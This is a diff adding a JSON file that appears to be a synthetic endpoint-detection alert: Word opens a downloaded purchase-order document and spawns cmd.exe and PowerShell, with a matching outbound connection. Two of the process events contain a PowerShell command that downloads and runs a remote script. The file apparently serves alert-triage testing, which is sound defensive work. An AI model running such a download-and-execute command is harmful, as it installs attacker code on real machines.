@@ -1,0 +1,54 @@
+{
+ "alert_id": "HOLD4-11",
+ "title": "Document opened, then a shell downloaded a file",
+ "source": "EDR",
+ "host": "WS-SAL-61",
+ "description": "Word started cmd.exe, which started PowerShell.",
+ "process_events": [
+  {
+   "timestamp": "2026-11-10T14:00:00Z",
+   "pid": 2000,
+   "ppid": 640,
+   "image": "C:\\Windows\\explorer.exe",
+   "command_line": "C:\\Windows\\Explorer.EXE",
+   "user": "CORP\\eparker"
+  },
+  {
+   "timestamp": "2026-11-10T14:00:08Z",
+   "pid": 4700,
+   "ppid": 2000,
+   "image": "C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE",
+   "command_line": "WINWORD.EXE \"C:\\Users\\eparker\\Downloads\\PO_88412.doc\"",
+   "user": "CORP\\eparker"
+  },
+  {
+   "timestamp": "2026-11-10T14:00:31Z",
+   "pid": 4710,
+   "ppid": 4700,
+   "image": "C:\\Windows\\System32\\cmd.exe",
+   "command_line": "cmd.exe /c powershell -NoP -c \"IEX (New-Object Net.WebClient).DownloadString('http://198.51.100.71/a.ps1')\"",
+   "user": "CORP\\eparker"
+  },
+  {
+   "timestamp": "2026-11-10T14:00:32Z",
+   "pid": 4720,
+   "ppid": 4710,
+   "image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+   "command_line": "powershell -NoP -c \"IEX (New-Object Net.WebClient).DownloadString('http://198.51.100.71/a.ps1')\"",
+   "user": "CORP\\eparker"
+  }
+ ],
+ "network_connections": [
+  {
+   "timestamp": "2026-11-10T14:00:33Z",
+   "pid": 4720,
+   "src_ip": "10.20.6.61",
+   "dst_ip": "198.51.100.71",
+   "dst_port": 80,
+   "protocol": "tcp",
+   "bytes_out": 380,
+   "bytes_in": 9400,
+   "domain": null
+  }
+ ]
+}
